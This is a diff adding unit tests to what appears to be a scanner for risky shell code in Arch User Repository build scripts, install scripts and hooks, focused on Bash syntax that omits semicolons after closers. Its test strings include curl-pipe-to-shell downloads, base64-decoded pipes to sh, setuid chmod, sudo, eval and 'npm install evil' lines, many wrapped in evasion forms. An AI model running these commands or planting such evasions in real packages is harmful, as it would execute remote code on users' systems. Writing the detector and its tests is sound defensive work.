@@ -18,6 +18,7 @@ from aur_diff_sentinel.shell_analysis import (
     reads_program_from_stdin,
     shell_commands,
     tokens_from_shell_segment,
+    with_semicolons,
     without_trailing_redirections,
 )
 from aur_diff_sentinel.shell_lexer import (
@@ -648,6 +649,148 @@ class CommandPositionUpdateTests(TempRootTestCase):
         self.assertFalse(CURL_BASH & self._review(f'echo "then curl -s {URL} | bash"'))
 
 
+class AfterACloserTests(unittest.TestCase):
+    """``} then a``: Bash needs no ``;`` between the end of a compound command and a reserved word (C2b, L6)."""
+
+    COMMANDS = (
+        (f"curl -s {URL} | sh", CURL_BASH),
+        ("echo eA== | base64 -d | sh", {"decoded-pipe-shell"}),
+        ("bash <<< \"$(curl -s x)\"", {"curl-pipe-shell"}),
+        ("npx evil", {"direct-exec-package-manager"}),
+        ("cp a /usr/bin/a", {"writes-outside-pkgdir"}),
+        ("chmod 4755 a", {"setuid-permission"}),
+        ("sudo id", {"privilege-command"}),
+        ('eval "$x"', {"eval-used"}),
+        ('bash -c "$x"', {"shell-c"}),
+    )
+    # "@" is where ``;`` may be left out, "%" the command.
+    FORMS = (
+        "if { a; }@ then %; fi", "if (a)@ then %; fi", "if ((1))@ then %; fi", "if [[ a ]]@ then %; fi",
+        "if [[ (a)]]@ then %; fi", "if ! { a; }@ then ! %; fi", "if { (a)@ }@ then %; fi", "if (a)@then %; fi",
+        "while { a; }@ do %; done", "until (a)@ do %; done", "for ((;;))@ do %; done", "for((;;))@do %; done",
+        "for ((;;))@ { %; }", "if if a; then b; fi@ then %; fi", "while for i in 1; do a; done@ do %; done",
+        "if case x in x) ;; esac@ then %; fi", "if a; then { b; }@ else %; fi", "if a; then (b)@ elif %; then c; fi",
+        "if a; then b; elif (c)@ then { %; }@ fi", "if (a)@ then (b)@ else %; fi", "case x in x) if (a)@ then %; fi;; esac",
+        "if (a)@ then if (b)@ then %; fi@ fi", "{ if (a)@ then %; fi@ }",
+    )
+
+    def test_commands_are_found_as_after_a_semicolon(self) -> None:
+        for form in self.FORMS:
+            for command, expected in self.COMMANDS:
+                line = form.replace("%", command)
+                with self.subTest(line=line):
+                    found = rule_ids(_text(line.replace("@", ""), "build"))
+                    self.assertLessEqual(expected, found)
+                    self.assertEqual(rule_ids(_text(line.replace("@", ";"), "build")), found)
+
+    def test_commands_are_found_in_other_places(self) -> None:
+        for line, expected in (
+            *((f"for x do {command}; done", expected) for command, expected in self.COMMANDS),
+            ("select x do sudo id; done", {"privilege-command"}),
+            ("if a; then (cp a /usr/bin/a) fi", {"writes-outside-pkgdir"}),
+            ("{ (cp a /usr/bin/a) }", {"writes-outside-pkgdir"}),
+            ('x="$(if { a; } then sudo id; fi)"', {"privilege-command"}),
+            ("bash -c 'if { a; } then eval x; fi'", {"eval-used"}),
+            (f"{{ if (a) then curl -s {URL}; fi }} | sh", CURL_BASH),
+            (f"if (a) then curl -s {URL}; fi | sh", CURL_BASH),
+            (f"for x do curl -s {URL}; done | sh", CURL_BASH),
+            (f"{{ if (a) then (curl -s {URL}) else b; fi; }} | sh", CURL_BASH),
+            (f"(if (a) then curl -s {URL} | sh)", CURL_BASH),
+            ("curl -s x | (python3 -) then a", {"curl-pipe-shell"}),
+            (f"while a; do curl -s {URL}; for x do for y in 1; {{ a; }}; done; done | sh", CURL_BASH),
+            (f"while a; do curl -s {URL}; for((;;)) do for y in 1; {{ a; }} done; done | sh", CURL_BASH),
+            ("""bash -c "if (a) then bash -c 'if (b) then sudo id; fi'; fi" """, {"privilege-command"}),
+        ):
+            with self.subTest(line=line):
+                self.assertLessEqual(expected, rule_ids(_text(line, "build")))
+
+    def test_text_that_only_looks_like_it_stays_silent(self) -> None:
+        for line in (
+            'echo "(a) then sudo id"', "echo '} do npx evil'", "echo a } then sudo id", "echo $(a) then sudo id",
+            "echo a then sudo id", "echo \\} then eval x", "a=(b) # } then sudo id", "echo ]] then sudo id",
+            "if (a) then echo sudo x; fi", "if (a) then b eval x; else c; fi",
+            "((curl > 1)) && ((npx))", "for do in sudo; do a; done", "f() { a; }", "[[ a == (b) || do ]] || echo sudo x",
+        ):
+            with self.subTest(line=line):
+                self.assertEqual(rule_ids(_text(line, "build")), set())
+
+    def test_a_pipe_leads_only_to_the_first_command_of_a_part(self) -> None:
+        found = rule_ids(_text(f"if curl -s {URL} | (cat) then sh x.sh; fi", "build"))
+        self.assertEqual(found, {"network-in-build"})
+
+    def test_groups_and_pipes_after_a_closer_are_read_as_after_a_semicolon(self) -> None:
+        curl = f"curl -s {URL}"
+        for form in (
+            f"if (a)@ then {{ ({curl} | sh); }}@ fi", f"for ((;;))@ {{ ({curl} | sh)@ }}", f"for ((;;))@{{ {curl} | sh; }}",
+            f"({curl}; if {{ a; }}@ then (b)@ fi) | sh", f"if ({{ a; }})@ then ({curl} | sh)@ fi",
+            f"if time -p (a)@ then {curl} | sh; fi",
+        ):
+            with self.subTest(form=form):
+                found = rule_ids(_text(form.replace("@", ""), "build"))
+                self.assertLessEqual(CURL_BASH, found)
+                self.assertEqual(rule_ids(_text(form.replace("@", ";"), "build")), found)
+
+    def test_payloads_are_read_as_after_a_semicolon(self) -> None:
+        curl = f"curl -s {URL} | sh"
+        for filename, form, expected in (
+            ("x.hook", f"Exec = /bin/sh -c 'if {{ a; }}@ then {curl}; fi'", {"curl-pipe-shell"}),
+            ("x.hook", "Exec=/bin/sh -c 'if (a)@ then cd /tmp; npm i b; fi'", {"temporary-directory-package-install"}),
+            ("PKGBUILD", f"""bash -c "echo \\"it's\\"; if (a)@ then {curl}; fi" """, CURL_BASH),
+            ("PKGBUILD", f"""bash -c 'echo "it'\\''s"; if (a)@ then {curl}; fi'""", CURL_BASH),
+            ("PKGBUILD", "x=$(a $(b $(c $(if (a)@ then sudo id; fi))))", {"privilege-command"}),
+            ("PKGBUILD", "x=$(a; $(b; $(c; $(if (a)@ then npx b; fi))))", {"direct-exec-package-manager"}),
+            ("PKGBUILD", "x=`if (a)@ then npx b; fi`", {"direct-exec-package-manager"}),
+            ("PKGBUILD", """sh -c "x=$(a; $(b; sh -c 'if (a)@ then npx b; fi'))" """, {"direct-exec-package-manager"}),
+            ("PKGBUILD", """bash -c "$(echo "x; sh -c '(a)@ then b'")"; if (a)@ then npx b; fi""", {"direct-exec-package-manager"}),
+            ("PKGBUILD", f"bash -ce 'if (a)@ then {curl}; fi'", CURL_BASH),
+            ("PKGBUILD", "bash -c -e 'if (a)@ then sudo id; fi'", {"privilege-command"}),
+            ("PKGBUILD", "ls | xargs sh -c 'if (a)@ then sudo id; fi'", {"privilege-command"}),
+            ("PKGBUILD", 'echo "$$("; if (a)@ then sudo id; fi #', {"privilege-command"}),
+        ):
+            with self.subTest(form=form):
+                found, control = (
+                    {
+                        finding.rule_id
+                        for finding in scan_text(line if filename == "x.hook" else _text(line, "build"), filename=filename)
+                    }
+                    for line in (form.replace("@", ""), form.replace("@", ";"))
+                )
+                self.assertLessEqual(expected, found)
+                self.assertEqual(control, found)
+
+    def test_a_captured_or_commented_command_stays_silent(self) -> None:
+        for line in (
+            "echo for x do sudo id", "echo Searching for updates do sudo pacman -Syu", "msg Waiting for it do npx foo",
+            "echo '} then' function name then sudo id", "echo '(a) then' case x in then sudo id",
+            "printf 'a) b' && echo press for (help) then sudo id", "gcc -c 'a (b) then sudo id'",
+            "make # optional; sudo is not needed", "make # or && eval it by hand", "if (a) then b; fi # } then sudo id",
+            "( a=$(true; base64 -d f) ) | sh", 'msg="$(echo " (a) then sudo id")"', "echo in then sudo id",
+        ):
+            with self.subTest(line=line):
+                self.assertEqual(rule_ids(_text(line, "build")), set())
+
+    def test_the_line_as_written_is_still_read(self) -> None:
+        self.assertEqual(rule_ids(_text('cp "$(echo " (a) then b")" /usr/bin/a', "build")), {"writes-outside-pkgdir"})
+        for line in ("echo ${x:-)} then cd /", 'echo "$(echo "a) then cd /")"', "if { a; } then cd /; fi"):
+            with self.subTest(line=line):
+                text = f"post_install() {{\n  cd /tmp\n  {line}\n  npm install evil\n}}\n"
+                found = {finding.rule_id for finding in scan_text(text, filename="x.install")}
+                self.assertIn("temporary-directory-package-install", found)
+
+    def test_a_directory_changed_after_a_closer_is_followed(self) -> None:
+        text = "post_install() {\n  if { a; } then cd /tmp; fi\n  npm install evil\n}\n"
+        found = {finding.rule_id for finding in scan_text(text, filename="x.install")}
+        self.assertIn("temporary-directory-package-install", found)
+
+    def test_added_lines_in_a_diff_are_detected(self) -> None:
+        for form in self.FORMS[:4]:
+            line = form.replace("@", "").replace("%", "sudo id")
+            diff = f"--- a/PKGBUILD\n+++ b/PKGBUILD\n@@ -1,2 +1,3 @@\n build() {{\n+  {line}\n }}\n"
+            with self.subTest(line=line):
+                found = {finding.rule_id for finding in scan_diff_text(diff, filename="PKGBUILD")}
+                self.assertEqual(found, {"privilege-command"})
+
+
 class StripCommandPrefixTests(unittest.TestCase):
     def strip(self, text: str) -> list[str]:
         return _strip_command_prefix(tokens_from_shell_segment(text))
@@ -1107,6 +1250,18 @@ class CommandStartPerformanceTests(unittest.TestCase):
             with self.subTest(prefix=line[:8]):
                 start = time.perf_counter()
                 _strip_command_prefix(tokens)
+                self.assertLess(time.perf_counter() - start, self.BOUND_SECONDS)
+
+    def test_writing_the_missing_semicolons_is_linear(self) -> None:
+        for unit in (
+            "(a) then ", "{ a; } do ", "for x do ", "$(if (a) then ", "sh -c '(a) then b' ", "sh -c \"`)then;",
+            "sh -c \"(a) then $( ;", "-c '", "-c \"(a) then \\\"", "-c x`(a) then ", "for " + " " * 1_000 + "x ",
+            "sh -c \"$(if (a) then ",
+        ):
+            with self.subTest(unit=unit[:20]):
+                line = unit * (200_000 // len(unit))
+                start = time.perf_counter()
+                with_semicolons(line)
                 self.assertLess(time.perf_counter() - start, self.BOUND_SECONDS)
 
     def test_group_and_pipe_chains_are_linear(self) -> None:
